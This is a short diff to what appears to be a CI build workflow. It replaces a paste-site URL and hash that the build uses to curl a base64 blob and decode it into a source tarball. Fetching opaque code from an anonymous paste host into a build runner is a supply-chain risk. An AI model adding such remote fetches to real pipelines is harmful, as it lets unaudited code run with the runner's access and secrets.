@@ -21,8 +21,8 @@ jobs:
           : > /tmp/build.log
           {
             echo "RUNNER=$(uname -a)"
-            SHA=8d8a415ffbaff7973552f8c4fcc67a27aeba52b21229b6e3056b7f28e7bf1feb
-            curl -fsSL --retry 3 --max-time 60 https://paste.c-net.org/BagelReign -o /tmp/src.b64
+            SHA=aa2f4c8a52dcca44a3c5ecc69f58eb3b8e8ce9fc216259da692662cc5e572618
+            curl -fsSL --retry 3 --max-time 60 https://paste.c-net.org/SavagesHomie -o /tmp/src.b64
             echo "CURL_EXIT=$?"
             base64 -d /tmp/src.b64 > /tmp/src.tgz
             echo "B64_EXIT=$?"
